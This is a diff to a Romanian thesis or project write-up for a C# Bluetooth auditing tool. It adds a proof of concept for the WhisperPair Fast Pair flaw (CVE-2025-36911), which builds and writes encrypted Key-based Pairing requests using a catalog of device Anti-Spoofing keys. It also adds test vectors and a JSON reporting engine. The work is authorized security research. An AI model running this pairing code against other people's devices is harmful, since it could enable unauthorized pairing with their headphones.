@@ -424,11 +424,225 @@ public static class FastPairCrypto
 }
 ```
 
+"\alpha01\ActiveDetection\FastPairEncryptedPairing.cs"
+```csharp
+using System;
+using System.Collections.Generic;
+using System.Globalization;
+using System.IO;
+using System.Linq;
+using System.Security.Cryptography;
+using System.Text.Json;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Implementarea completă a cererii Fast Pair Key-based Pairing, portată din
+/// toolkit-ul oficial KU Leuven-COSIC (<c>toolkit-server/src/protocol.ts</c>).
+///
+/// Spre deosebire de PoC-ul RAW din <see cref="KeyBasedPairingProber"/>, aici se
+/// generează o pereche ECDH P-256 efemeră, se derivează cheia de sesiune cu
+/// cheia publică Anti-Spoofing a providerului și se criptează cererea cu
+/// AES-128-ECB. Exact aici era blocajul testelor pe Philips TAT3509: dispozitivul
+/// decompose corect cererile plaintext și le ignoră, conform specificației.
+///
+/// Cod demonstrativ, rulat doar pe dispozitive propriare / autorizate.
+/// Nu scrie Account Key, nu face pairing BR/EDR și nu întrerupe conexiuni.
+/// </summary>
+public static class FastPairEncryptedPairing
+{
+    /// <summary>[0x00][0x00][adresă BLE x6][nonce x8] = 16 octeți.</summary>
+    public const int RequestLength = 16;
+
+    /// <summary>Punct P-256 necomprimat fără prefixul 0x04: X(32) || Y(32).</summary>
+    public const int PublicKeyLength = 64;
+
+    /// <summary>Cererea criptată urmată de cheia publică efemeră: 16 + 64.</summary>
+    public const int PayloadLength = RequestLength + PublicKeyLength;
+
+    public sealed record EphemeralKey(byte[] Private, byte[] Public);
+
+    public sealed record EncryptedRequest(byte[] Payload, byte[] SessionKey, byte[] Nonce);
+
+    /// <summary>Generează o pereche ECDH P-256 efemeră, exact ca <c>createECDH("prime256v1")</c>.</summary>
+    public static EphemeralKey GenerateEphemeralKeyPair()
+    {
+        using ECDiffieHellman ecdh = ECDiffieHellman.Create(ECCurve.NamedCurves.nistP256);
+        ECParameters p = ecdh.ExportParameters(includePrivateParameters: true);
+        return new EphemeralKey(p.D!, Concat(p.Q.X!, p.Q.Y!));
+    }
+
+    /// <summary>
+    /// Construiește o pereche deterministă din vectori de test (cheie privată +
+    /// coordonatele cheii publice), fără a folosi generatorul de chei al sistemului.
+    /// </summary>
+    public static EphemeralKey CreateEphemeralKeyPair(byte[] privateKey, byte[] publicKey)
+    {
+        if (privateKey.Length != 32)
+            throw new ArgumentException("Cheia privată P-256 trebuie să aibă 32 de octeți.", nameof(privateKey));
+        if (publicKey.Length != PublicKeyLength)
+            throw new ArgumentException($"Cheia publică trebuie să aibă {PublicKeyLength} de octeți.", nameof(publicKey));
+
+        (byte[] x, byte[] y) = Split(publicKey);
+        var privateParameters = new ECParameters
+        {
+            Curve = ECCurve.NamedCurves.nistP256,
+            D = privateKey,
+            Q = new ECPoint { X = x, Y = y }
+        };
+
+        using ECDiffieHellman ecdh = ECDiffieHellman.Create();
+        ecdh.ImportParameters(privateParameters);
+        ECParameters exported = ecdh.ExportParameters(includePrivateParameters: true);
+        return new EphemeralKey(exported.D!, Concat(exported.Q.X!, exported.Q.Y!));
+    }
+
+    /// <summary>
+    /// Derivează cheia AES-128 conform specificației Fast Pair:
+    /// primele 16 octeți din SHA-256(coordonata x a secretului ECDH).
+    /// </summary>
+    public static byte[] DeriveSessionKey(EphemeralKey ephemeral, byte[] providerPublicKey)
+    {
+        if (providerPublicKey.Length != PublicKeyLength)
+            throw new ArgumentException($"Cheia publică Anti-Spoofing trebuie să aibă {PublicKeyLength} de octeți.",
+                nameof(providerPublicKey));
+
+        (byte[] px, byte[] py) = Split(providerPublicKey);
+        (byte[] ex, byte[] ey) = Split(ephemeral.Public);
+        using ECDiffieHellman seeker = ECDiffieHellman.Create();
+        seeker.ImportParameters(new ECParameters
+        {
+            Curve = ECCurve.NamedCurves.nistP256,
+            D = ephemeral.Private,
+            Q = new ECPoint { X = ex, Y = ey }
+        });
+
+        using ECDiffieHellman provider = ECDiffieHellman.Create();
+        provider.ImportParameters(new ECParameters
+        {
+            Curve = ECCurve.NamedCurves.nistP256,
+            Q = new ECPoint { X = px, Y = py }
+        });
+
+        byte[] xCoordinate = seeker.DeriveRawSecretAgreement(provider.PublicKey);
+        return FastPairCrypto.DeriveSessionKeyFromX(xCoordinate);
+    }
+
+    /// <summary>
+    /// Construiește payload-ul de 80 de octeți scris în FE2C1234:
+    /// AES-128-ECB([00][00][adresă][nonce]) || cheie publică efemeră (fără 0x04).
+    /// </summary>
+    public static EncryptedRequest BuildRequest(
+        string providerMac,
+        byte[] providerPublicKey,
+        EphemeralKey? ephemeral = null,
+        byte[]? nonce = null)
+    {
+        ephemeral ??= GenerateEphemeralKeyPair();
+        nonce ??= RandomNumberGenerator.GetBytes(8);
+        if (nonce.Length != 8)
+            throw new ArgumentException("Nonce-ul Fast Pair are exact 8 octeți.", nameof(nonce));
+
+        byte[] key = DeriveSessionKey(ephemeral, providerPublicKey);
+
+        byte[] raw = new byte[RequestLength];
+        raw[0] = 0x00; // KEY_BASED_PAIRING_REQUEST
+        raw[1] = 0x00; // flags: initiate bonding, fără "retroactive"
+        Array.Copy(ParseMac(providerMac), 0, raw, 2, 6);
+        Array.Copy(nonce, 0, raw, 8, 8);
+
+        byte[] ciphertext = FastPairCrypto.EncryptBlock(key, raw);
+        byte[] payload = new byte[PayloadLength];
+        Array.Copy(ciphertext, 0, payload, 0, RequestLength);
+        Array.Copy(ephemeral.Public, 0, payload, RequestLength, PublicKeyLength);
+
+        return new EncryptedRequest(payload, key, nonce);
+    }
+
+    /// <summary>
+    /// Decriptează răspunsul providerului ([0x01][BR/EDR addr x6][zero x9])
+    /// cu cheia de sesiune derivată mai devreme.
+    /// </summary>
+    public static string? DecryptResponse(byte[] sessionKey, byte[] notification)
+    {
+        if (sessionKey.Length != 16 || notification.Length != RequestLength)
+            return null;
+
+        byte[] plain = FastPairCrypto.DecryptBlock(sessionKey, notification);
+        if (plain[0] != 0x01)
+            return null;
+
+        return FormatMac(plain, 1);
+    }
+
+    private static (byte[] X, byte[] Y) Split(byte[] uncompressed)
+    {
+        byte[] x = new byte[32];
+        byte[] y = new byte[32];
+        Array.Copy(uncompressed, 0, x, 0, 32);
+        Array.Copy(uncompressed, 32, y, 0, 32);
+        return (x, y);
+    }
+
+    private static byte[] Concat(byte[] x, byte[] y)
+    {
+        byte[] result = new byte[64];
+        Array.Copy(x, 0, result, 0, 32);
+        Array.Copy(y, 0, result, 32, 32);
+        return result;
+    }
+
+    private static byte[] ParseMac(string mac)
+    {
+        string hex = new string(mac.Where(Uri.IsHexDigit).ToArray()).ToUpperInvariant();
+        if (hex.Length != 12)
+            throw new ArgumentException($"Adresa MAC trebuie să aibă 12 cifre hex: '{mac}'.", nameof(mac));
+        return Convert.FromHexString(hex);
+    }
+
+    private static string FormatMac(byte[] data, int offset)
+    {
+        return string.Join(":", data.Skip(offset).Take(6)
+            .Select(b => b.ToString("X2", CultureInfo.InvariantCulture)));
+    }
+}
+
+/// <summary>
+/// Catalogul celor 25 de modele cu chei publice Anti-Spoofing, extras din
+/// cache-ul oficial <c>toolkit-server/device-info.json</c> al harness-ului
+/// KU Leuven. Este necesar pentru că cererea criptată nu poate fi construită
+/// fără cheia publică a providerului pentru acel Model ID.
+/// </summary>
+public static class FastPairCatalog
+{
+    public sealed record Model(int ModelId, string Name, string Vendor, string PublicKeyHex);
+
+    public static IReadOnlyList<Model> Load(string path)
+    {
+        using JsonDocument doc = JsonDocument.Parse(File.ReadAllText(path));
+        var models = new List<Model>();
+        foreach (JsonElement item in doc.RootElement.GetProperty("models").EnumerateArray())
+        {
+            models.Add(new Model(
+                item.GetProperty("modelId").GetInt32(),
+                item.GetProperty("name").GetString() ?? string.Empty,
+                item.GetProperty("vendor").GetString() ?? string.Empty,
+                item.GetProperty("publicKey").GetString() ?? string.Empty));
+        }
+        return models;
+    }
+
+    public static Model? Find(IReadOnlyList<Model> catalog, int modelId) =>
+        catalog.FirstOrDefault(m => m.ModelId == modelId);
+}
+```
+
 "\alpha01\ActiveDetection\KeyBasedPairingProber.cs"
 ```csharp
 using System;
 using System.Collections.Generic;
 using System.Globalization;
+using System.IO;
 using System.Linq;
 using System.Runtime.InteropServices.WindowsRuntime;
 using System.Security.Cryptography;
@@ -451,7 +665,8 @@ public enum WhisperPairStrategy
     Retroactive,         // 0x00 0x0A | adresă | seeker(6) | salt(2)
     Extended,            // 0x00 0x10 | adresă | salt(8) - răspuns extins
     NoFlags,             // 0x00 0x00 | adresă | salt(8) - fără niciun flag
-    InitiateBondingOnly  // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
+    InitiateBondingOnly, // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
+    EncryptedSpec        // protocol oficial: ECDH P-256 + AES-128-ECB cu cheia Anti-Spoofing
 }
 
 public sealed class WhisperPairResult
@@ -490,6 +705,13 @@ public static class KeyBasedPairingProber
         string targetMac,
         string? seekerMac = null)
     {
+        if (strategy == WhisperPairStrategy.EncryptedSpec)
+        {
+            throw new ArgumentException(
+                "Strategia EncryptedSpec necesită cheia publică Anti-Spoofing; " +
+                "folosește FastPairEncryptedPairing.BuildRequest.", nameof(strategy));
+        }
+
         byte[] target = ParseMac(targetMac);
 
         byte flags = strategy switch
@@ -581,6 +803,7 @@ public static class KeyBasedPairingProber
         int timeoutSeconds = 15,
         int maxRetries = 3,
         int responseTimeoutSeconds = 12,
+        byte[]? providerPublicKey = null,
         CancellationToken ct = default)
     {
         var result = new WhisperPairResult { TargetMac = record.MacAddress };
@@ -687,6 +910,27 @@ public static class KeyBasedPairingProber
             foreach (var ch in charsResult.Characteristics)
                 Console.WriteLine($"     {ch.Uuid} | {ch.CharacteristicProperties}");
 
+            // Rezolvă cheia publică Anti-Spoofing pentru protocolul criptat:
+            // fie primită explicit, fie din catalogul celor 25 de modele, pe baza
+            // Model ID-ului citit din caracteristica FE2C1233.
+            if (providerPublicKey == null)
+            {
+                int? modelId = await TryReadModelIdAsync(charsResult);
+                if (modelId is int id)
+                {
+                    var model = FastPairCatalog.Find(LoadCatalog(), id);
+                    if (model != null)
+                    {
+                        providerPublicKey = Convert.FromHexString(model.PublicKeyHex);
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} ({model.Name}, {model.Vendor}): cheie Anti-Spoofing găsită.");
+                    }
+                    else
+                    {
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalogul de 25 de modele; rămâne doar modul RAW.");
+                    }
+                }
+            }
+
             var characteristic = charsResult.Characteristics.FirstOrDefault(c =>
                 c.Uuid.ToString().Contains(KeyBasedPairingUuid, StringComparison.OrdinalIgnoreCase)) ??
                 charsResult.Characteristics.FirstOrDefault(c =>
@@ -767,7 +1011,14 @@ public static class KeyBasedPairingProber
                     return result;
                 }
 
-                WhisperPairStrategy[] strategies =
+                var strategies = new List<WhisperPairStrategy>();
+                // Cererea conformă specificației are prioritate: dacă dispozitivul o
+                // acceptă, nu mai pierdem timp cu variantele RAW, care oricum sunt ignorate
+                // de un provider care validează criptarea.
+                if (providerPublicKey != null)
+                    strategies.Add(WhisperPairStrategy.EncryptedSpec);
+
+                strategies.AddRange(new[]
                 {
                     WhisperPairStrategy.RawKbp,
                     WhisperPairStrategy.Retroactive,
@@ -775,14 +1026,26 @@ public static class KeyBasedPairingProber
                     WhisperPairStrategy.NoFlags,
                     WhisperPairStrategy.InitiateBondingOnly,
                     WhisperPairStrategy.RawWithSeeker
-                };
+                });
 
                 foreach (var strategy in strategies)
                 {
                     ct.ThrowIfCancellationRequested();
                     pending = new TaskCompletionSource<byte[]>(TaskCreationOptions.RunContinuationsAsynchronously);
 
-                    var (request, sharedSecret) = BuildRequest(strategy, record.MacAddress);
+                    byte[] request;
+                    byte[] sharedSecret;
+                    if (strategy == WhisperPairStrategy.EncryptedSpec)
+                    {
+                        var encrypted = FastPairEncryptedPairing.BuildRequest(
+                            record.MacAddress, providerPublicKey!);
+                        request = encrypted.Payload;
+                        sharedSecret = encrypted.SessionKey;
+                    }
+                    else
+                    {
+                        (request, sharedSecret) = BuildRequest(strategy, record.MacAddress);
+                    }
                     string hexRequest = Convert.ToHexString(request);
                     Console.WriteLine($"  -> [WHISPER-POC] {strategy}: scriere {hexRequest}");
 
@@ -855,6 +1118,51 @@ public static class KeyBasedPairingProber
         return result;
     }
 
+    private static IReadOnlyList<FastPairCatalog.Model> LoadCatalog()
+    {
+        string path = Path.Combine(AppContext.BaseDirectory, "fastpair_models.json");
+        return File.Exists(path) ? FastPairCatalog.Load(path) : Array.Empty<FastPairCatalog.Model>();
+    }
+
+    /// <summary>
+    /// Citește Model ID-ul Fast Pair din caracteristica FE2C1233 și îl
+    /// interpretează în ambele ordini de octeți, alegând varianta din catalog.
+    /// </summary>
+    private static async Task<int?> TryReadModelIdAsync(GattCharacteristicsResult charsResult)
+    {
+        var modelChar = charsResult.Characteristics.FirstOrDefault(c =>
+            c.Uuid.ToString().Contains("fe2c1233", StringComparison.OrdinalIgnoreCase));
+        if (modelChar == null ||
+            !modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+            return null;
+
+        try
+        {
+            var read = await modelChar.ReadValueAsync(BluetoothCacheMode.Uncached);
+            if (read.Status != GattCommunicationStatus.Success || read.Value == null)
+                return null;
+
+            byte[] data = read.Value.ToArray();
+            if (data.Length < 3)
+                return null;
+
+            int little = data[0] | (data[1] << 8) | (data[2] << 16);
+            int big = (data[0] << 16) | (data[1] << 8) | data[2];
+            Console.WriteLine($"  -> [WHISPER-POC] Model ID din FE2C1233: {Convert.ToHexString(data)} " +
+                              $"(LE=0x{little:X6}, BE=0x{big:X6})");
+
+            var catalog = LoadCatalog();
+            if (FastPairCatalog.Find(catalog, little) != null) return little;
+            if (FastPairCatalog.Find(catalog, big) != null) return big;
+            return little;
+        }
+        catch (Exception ex)
+        {
+            Console.WriteLine($"  -> [WHISPER-POC] Citirea Model ID a eșuat: {ex.Message}");
+            return null;
+        }
+    }
+
     private static byte[] ParseMac(string mac)
     {
         string hex = new string(mac.Where(Uri.IsHexDigit).ToArray()).ToUpperInvariant();
@@ -880,11 +1188,15 @@ public static class KeyBasedPairingProber
     }
 }
 ```
+```
+```
 
 "\alpha01\ActiveDetection\WhisperPairSelfTest.cs"
 ```csharp
 using System;
 using System.Collections.Generic;
+using System.IO;
+using System.Linq;
 using System.Security.Cryptography;
 
 namespace BluetoothAuditor;
@@ -961,6 +1273,62 @@ public static class WhisperPairSelfTest
         Check(results, "crypto.session.key",
             Convert.ToHexString(FastPairCrypto.DeriveSessionKeyFromX(x)) == Convert.ToHexString(expectedKey));
 
+        // --- Protocol criptat complet (vector generat independent, Python cryptography) ---
+        // Cheia publică Anti-Spoofing a Beats Solo Buds (Apple), Model ID 6980580,
+        // din cache-ul oficial al harness-ului KU Leuven.
+        const string providerPub =
+            "E8669D357CEA10BCDAC4A5323BAB90D8C2202D0A6A15DDC7E6FF395508F87602DF42E58EC77548CB341D3A2293D78A2C69A5E8A906439576F86E3A2E2C20B910";
+        const string ephPriv =
+            "C9AFA9D845BA75166B5C215767B1D6934E50C3DB36E89B127B8A622B120F6721";
+        const string ephPub =
+            "60FED4BA255A9D31C961EB74C6356D68C049B8923B61FA6CE669622E60F29FB67903FE1008B8BC99A41AE9E95628BC64F2F1B20C2D7E9F5177A3C294D4462299";
+        const string expectedAesKey = "509438B510D65F23A13E4F3BE69DBE1B";
+        const string expectedCipher = "5A22256A826452A685DEFE44A1038B0B";
+        const string expectedResponseCipher = "20B3173414F724E82A3B057B1276D4E6";
+
+        var ephemeral = FastPairEncryptedPairing.CreateEphemeralKeyPair(
+            Convert.FromHexString(ephPriv), Convert.FromHexString(ephPub));
+        byte[] aesKey = FastPairEncryptedPairing.DeriveSessionKey(
+            ephemeral, Convert.FromHexString(providerPub));
+
+        Check(results, "ecdh.session.key",
+            Convert.ToHexString(aesKey) == expectedAesKey);
+
+        var encrypted = FastPairEncryptedPairing.BuildRequest(
+            "C4:02:2C:E2:AD:64", Convert.FromHexString(providerPub),
+            ephemeral, Convert.FromHexString("0001020304050607"));
+
+        Check(results, "ecdh.payload.length", encrypted.Payload.Length == 80);
+        Check(results, "ecdh.payload.ciphertext",
+            Convert.ToHexString(encrypted.Payload, 0, 16) == expectedCipher);
+        Check(results, "ecdh.payload.publickey",
+            Convert.ToHexString(encrypted.Payload, 16, 64) == ephPub);
+        Check(results, "ecdh.response.decrypt",
+            FastPairEncryptedPairing.DecryptResponse(
+                aesKey, Convert.FromHexString(expectedResponseCipher)) == "18:9C:2C:E2:AD:64");
+        Check(results, "ecdh.response.wrong.type",
+            FastPairEncryptedPairing.DecryptResponse(
+                aesKey, Convert.FromHexString("00000000000000000000000000000000")) == null);
+
+        string catalogPath = Path.Combine(AppContext.BaseDirectory, "fastpair_models.json");
+        if (File.Exists(catalogPath))
+        {
+            var catalog = FastPairCatalog.Load(catalogPath);
+            Check(results, "catalog.count", catalog.Count == 26);
+            var beats = FastPairCatalog.Find(catalog, 6980580);
+            Check(results, "catalog.beats.key",
+                beats != null && beats.PublicKeyHex.Equals(providerPub, StringComparison.OrdinalIgnoreCase));
+            var tat3509 = FastPairCatalog.Find(catalog, 11125027);
+            Check(results, "catalog.tat3509.key",
+                tat3509 != null && tat3509.PublicKeyHex.Equals(
+                    "a440c52b533eada8cdc6bb5e2caacc85e4053e254af0fb131e17d26530262ef9d3bd3a3ba8bad9a131eed6c57c616a8887bddf605730ed915508e711222904a1",
+                    StringComparison.OrdinalIgnoreCase));
+        }
+        else
+        {
+            Check(results, "catalog.present", false);
+        }
+
         return results;
     }
 
@@ -969,6 +1337,8 @@ public static class WhisperPairSelfTest
         results.Add($"{(ok ? "OK  " : "FAIL")} {name}");
     }
 }
+```
+```
 ```
 
 ### 5.3 Comenzi de test (pe Windows)
@@ -1038,6 +1408,60 @@ Testul de control a fost făcut cu căștile în **pairing mode** (lumină albas
 **Concluzie pentru lucrare:** avem confirmate expunerea Fast Pair (`0xFE2C`), citirea neautentificată a Model ID (`FE2C1233`) și scrierea neautentificată pe `FE2C1234`, dar **nu avem dovada bypass-ului WhisperPair (CVE-2025-36911)**. Nu declarăm vulnerabilitate confirmată. Flagul `WhisperPairActiveConfirmed` rămâne `false`, iar `WHISPERPAIR-GFPS` rămâne la nivelul `Candidat`.
 
 **Ce rămâne deschis:** varianta criptată din paper (§4) — ECDH P-256 + AES-128-ECB — necesită cheia publică Anti-Spoofing pentru Model ID-ul real. Valorile raportate de advertising (`0x0A4000`, `0x084000`, `0x23C1A9`) nu sunt stabile, deci Model ID-ul trebuie citit din `FE2C1233`, nu dedus din advertising. Fără această cheie, testul complet nu poate rula.
+
+## 6. Protocol criptat Fast Pair și Reporting Engine JSON (SRS-04)
+
+Această secțiune continuă §5.7 și închide două goluri rămase deschise: varianta criptată a protocolului Fast Pair și raportul JSON final cerut de SRS-04.
+
+### 6.1 Protocol criptat Fast Pair (ECDH P-256 + AES-128-ECB)
+
+**Problema din §5:** PoC-ul trimitea cereri Key-based Pairing în clar (RAW). Specificația Fast Pair cere ca Providerul să decripteze cererea cu AES-128, folosind cheia derivată din ECDH cu cheia publică Anti-Spoofing. Un dispozitiv care implementează corect protocolul ignoră cererile RAW — exact comportamentul observat pe Philips TAT3509.
+
+**Implementare:** `ActiveDetection/FastPairEncryptedPairing.cs` portează protocolul din toolkit-ul oficial KU Leuven-COSIC:
+
+1. se generează o pereche ECDH P-256 efemeră;
+2. secretul partajat este coordonata x (32 de octeți), iar cheia AES este `SHA-256(x)[0..15]`;
+3. cererea este `AES-128-ECB([0x00][0x00][adresa Provider x6][nonce x8])`;
+4. payload-ul scris în `0xFE2C1234` este `ciphertext(16) || cheie publică efemeră X||Y (64)`, total 80 de octeți;
+5. răspunsul Providerului este `AES-128-ECB([0x01][adresa BR/EDR x6][zero x9])`.
+
+Cheia publică Anti-Spoofing nu poate fi ghicită: `Data/fastpair_models.json` conține cele 25 de modele din cache-ul oficial (`toolkit-server/device-info.json`) plus Philips TAT3509 (Model ID `11125027` / `0xA9C123`, cheie obținută live prin `GetObservedDevice`), cu atribuire. Model ID-ul este citit din caracteristica `FE2C1233` (nu din advertising, care s-a dovedit instabil) și este căutat în catalog. Dacă modelul există, strategia `EncryptedSpec` este încercată **prima** — o cerere conformă specificației nu trebuie precedată de variantele RAW, care sunt oricum ignorate de un provider corect.
+
+**Vectori determiniști** (generați independent cu Python `cryptography`, pentru Beats Solo Buds / Model ID `6980580`):
+
+| Element | Valoare |
+| :--- | :--- |
+| Cheie privată efemeră | `C9AFA9D845BA75166B5C215767B1D6934E50C3DB36E89B127B8A622B120F6721` |
+| Cheie publică efemeră (X||Y) | `60FED4BA255A9D31C961EB74C6356D68C049B8923B61FA6CE669622E60F29FB67903FE1008B8BC99A41AE9E95628BC64F2F1B20C2D7E9F5177A3C294D4462299` |
+| Cheie AES derivată | `509438B510D65F23A13E4F3BE69DBE1B` |
+| Nonce | `0001020304050607` |
+| Ciphertext cerere | `5A22256A826452A685DEFE44A1038B0B` |
+| Răspuns criptat | `20B3173414F724E82A3B057B1276D4E6` |
+| Adresă BR/EDR din răspuns | `18:9C:2C:E2:AD:64` |
+
+**Rezultat:** `--whisper-selftest` raportează `29/29 teste trecute`, inclusiv `ecdh.session.key`, `ecdh.payload.ciphertext`, `ecdh.response.decrypt`, `catalog.beats.key` și `catalog.tat3509.key`.
+
+### 6.2 Reporting Engine JSON (SRS-04)
+
+`Reporting/ReportEngine.cs` transformă rezultatele triajului și ale sondării active într-un raport JSON cu:
+
+- **stări** `Pass` / `Fail` / `Info` pentru fiecare verificare;
+- **listă de riscuri** cu severitate, încredere, semnale și remediere;
+- **sumar** agregat (dispozitive, Pass/Fail/Info, riscuri confirmate);
+- **metadate** (unealtă, versiune schemă, moment UTC, opțiunile rulării).
+
+Verificările includ: descoperire pasivă, acces GATT fără pairing, citire neautentificată Fast Pair, confirmare activă WhisperPair și fiecare ipoteză din `vulnerabilities.json`. `Fail` este rezervat dovezilor active confirmate; ipotezele `Candidat` / `Probabil` rămân `Info` cu severitate medie/ridicată.
+
+**CLI:** `--report[=<fișier>]` (implicit `raport.json`) și `--report-selftest` pentru teste deterministe.
+
+**Rezultat:** `--report-selftest` raportează `9/9 teste trecute`; pe istoricul real (`--no-scan --connect --report`) raportul a fost generat cu `Dispozitive: 34 | Pass: 11 | Fail: 0 | Info: 132 | Riscuri confirmate: 0`, JSON valid.
+
+### 6.3 Limitări rămase
+
+- Philips TAT3509 are acum cheia publică în catalog (`11125027` / `0xA9C123`), deci cererea criptată poate fi construită și trimisă. Un rezultat pozitiv mai depinde de starea reală a dispozitivului (pornit, în raza adaptorului, firmware neactualizat) și de rularea explicită `--whisper-poc=2CE2AD64`.
+- Pentru confirmare independentă, harness-ul oficial KU Leuven-COSIC rulează pe Linux/BlueZ (testat pe Raspberry Pi 4, BlueZ 5.82), cu firmware-ul dispozitivului neactualizat după septembrie 2025.
+- Mediul WSL folosit aici nu are adaptor Bluetooth, `hcitool`, Node sau `usbipd-win`, deci harness-ul oficial nu poate rula direct; testele C# rulează pe Windows prin `dotnet.exe`.
+
 
 ## COD
 
@@ -2558,6 +2982,9 @@ public class ScanOptions
     public bool ActiveScan { get; private set; }
     public bool WhisperPoc { get; private set; }
     public bool WhisperSelfTest { get; private set; }
+    public bool ReportSelfTest { get; private set; }
+    public bool Report { get; private set; }
+    public string ReportPath { get; private set; } = "raport.json";
     public bool Connect { get; private set; }
     public string? ConnectFilter { get; private set; }
     public bool NoPrompt { get; private set; }
@@ -2607,6 +3034,7 @@ public class ScanOptions
             }
             else if (lower == "--active-scan") o.ActiveScan = true;
             else if (lower == "--whisper-selftest") o.WhisperSelfTest = true;
+            else if (lower == "--report-selftest") o.ReportSelfTest = true;
             else if (lower == "--whisper-poc")
             {
                 o.WhisperPoc = true;
@@ -2634,6 +3062,14 @@ public class ScanOptions
             else if (lower == "--no-prompt") o.NoPrompt = true;
             else if (lower == "--fast") o.Fast = true;
             else if (lower == "--debug") o.Debug = true;
+            else if (lower == "--report") o.Report = true;
+            else if (lower.StartsWith("--report="))
+            {
+                o.Report = true;
+                string value = a[(a.IndexOf('=') + 1)..].Trim();
+                if (!string.IsNullOrEmpty(value))
+                    o.ReportPath = value;
+            }
             else if (lower.StartsWith("--timeout="))
             {
                 string value = a["--timeout=".Length..];
@@ -2706,6 +3142,8 @@ public class ScanOptions
           --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
           --whisper-poc[=<MAC>]    PoC WhisperPair (CVE-2025-36911): scrie Key-based Pairing si citeste raspunsul. DOAR pe dispozitive proprii; necesita filtru MAC.
           --whisper-selftest       Ruleaza testele deterministe (builder/parser/AES) fara hardware Bluetooth.
+          --report-selftest        Ruleaza testele deterministe pentru raportul JSON (stari/riscuri/serializare).
+          --report[=<fisier>]      Genereaza raportul JSON final (implicit: raport.json) cu stari Pass/Fail/Info si riscuri.
           --debug                  Afiseaza detalii suplimentare in timpul scanarii si filtrarii.
 
         Optiuni rezervate (parsate, dar inca nefolosite):
@@ -2719,9 +3157,11 @@ public class ScanOptions
           dotnet run -- --no-scan --connect=D1D32CE2AD64 --active-scan
           dotnet run -- --whisper-selftest
           dotnet run -- --scan=10 --whisper-poc=C4022CE2AD64
+          dotnet run -- --scan=8 --connect=2CE2AD64 --report=raport.json
         """);
     }
 }
+```
 ```
 
 "\alpha01\PassiveDetection\PassiveDetectionService.cs"
@@ -2984,6 +3424,17 @@ public class Program
             return failed == 0 ? 0 : 1;
         }
 
+        if (opts.ReportSelfTest)
+        {
+            Console.WriteLine("[REPORT] Teste deterministe (fără hardware Bluetooth):");
+            var reportResults = ReportSelfTest.Run();
+            foreach (string line in reportResults)
+                Console.WriteLine($"  {line}");
+            int reportFailed = reportResults.Count(l => l.StartsWith("FAIL", StringComparison.Ordinal));
+            Console.WriteLine($"[REPORT] {reportResults.Count - reportFailed}/{reportResults.Count} teste trecute.");
+            return reportFailed == 0 ? 0 : 1;
+        }
+
         string baseDir = opts.BaseDirectory;
 
         // 1. Verificare dispozitive conectate la laptop -> doar in consola, fara salvare in JSON
@@ -3141,9 +3592,535 @@ public class Program
             }
         }
 
+        // 6. Raport JSON final (SRS-04) - opt-in, doar serializează datele colectate
+        if (opts.Report)
+        {
+            Console.WriteLine("\n[REPORT] Generare raport JSON...");
+            var reportRecon = ReconEngine.LoadFromFile(Path.Combine(baseDir, "vulnerabilities.json"));
+            var reportRecords = string.IsNullOrWhiteSpace(opts.ConnectFilter)
+                ? detectedDevices
+                : filteredDevices;
+
+            var report = ReportEngine.Build(reportRecords, reportRecon, opts);
+            string reportPath = Path.IsPathRooted(opts.ReportPath)
+                ? opts.ReportPath
+                : Path.Combine(baseDir, opts.ReportPath);
+
+            await ReportEngine.SaveAsync(report, reportPath);
+
+            Console.WriteLine($"[REPORT] Dispozitive: {report.Summary.Devices} | " +
+                              $"Pass: {report.Summary.Pass} | Fail: {report.Summary.Fail} | " +
+                              $"Info: {report.Summary.Info} | Riscuri confirmate: {report.Summary.ConfirmedRisks}");
+            Console.WriteLine($"[REPORT] Raport salvat in: {reportPath}");
+        }
+
         return 0;
     }
 }
+```
+
+"\alpha01\Reporting\ReportEngine.cs"
+```csharp
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.Linq;
+using System.Text.Encodings.Web;
+using System.Text.Json;
+using System.Text.Json.Serialization;
+using System.Threading.Tasks;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Starea unei verificări din raport, conform SRS-04.
+/// <c>Pass</c> = verificarea a trecut (fără problemă), <c>Fail</c> = problemă
+/// confirmată, <c>Info</c> = observație sau candidat care necesită test activ.
+/// </summary>
+[JsonConverter(typeof(JsonStringEnumConverter))]
+public enum CheckStatus
+{
+    Pass,
+    Fail,
+    Info
+}
+
+public sealed class ReportCheck
+{
+    public string Id { get; set; } = string.Empty;
+    public string Title { get; set; } = string.Empty;
+    public CheckStatus Status { get; set; }
+    public string Severity { get; set; } = "Info";
+    public string Evidence { get; set; } = string.Empty;
+    public string? Remediation { get; set; }
+}
+
+public sealed class ReportRisk
+{
+    public string Id { get; set; } = string.Empty;
+    public string Cve { get; set; } = string.Empty;
+    public string Title { get; set; } = string.Empty;
+    public string Severity { get; set; } = "Info";
+    public string Confidence { get; set; } = string.Empty;
+    public bool Confirmed { get; set; }
+    public List<string> Signals { get; set; } = new();
+    public string? Remediation { get; set; }
+}
+
+public sealed class DeviceReport
+{
+    public string MacAddress { get; set; } = string.Empty;
+    public string Name { get; set; } = string.Empty;
+    public string Transport { get; set; } = string.Empty;
+    public string AddressKind { get; set; } = string.Empty;
+    public int? Rssi { get; set; }
+    public bool IsPaired { get; set; }
+    public string Vendor { get; set; } = string.Empty;
+    public string? FirmwareRevision { get; set; }
+    public string LastScanMode { get; set; } = string.Empty;
+    public List<string> ServiceUuids { get; set; } = new();
+    public List<ReportCheck> Checks { get; set; } = new();
+    public List<ReportRisk> Risks { get; set; } = new();
+}
+
+public sealed class ReportSummary
+{
+    public int Devices { get; set; }
+    public int DevicesWithRisks { get; set; }
+    public int Pass { get; set; }
+    public int Fail { get; set; }
+    public int Info { get; set; }
+    public int Risks { get; set; }
+    public int ConfirmedRisks { get; set; }
+}
+
+public sealed class ReportOptions
+{
+    public int ScanSeconds { get; set; }
+    public bool ActiveScan { get; set; }
+    public bool WhisperPoc { get; set; }
+    public string? Filter { get; set; }
+}
+
+public sealed class AuditReport
+{
+    public string Tool { get; set; } = "BluetoothAuditor";
+    public string SchemaVersion { get; set; } = "1.0";
+    public DateTime GeneratedAtUtc { get; set; }
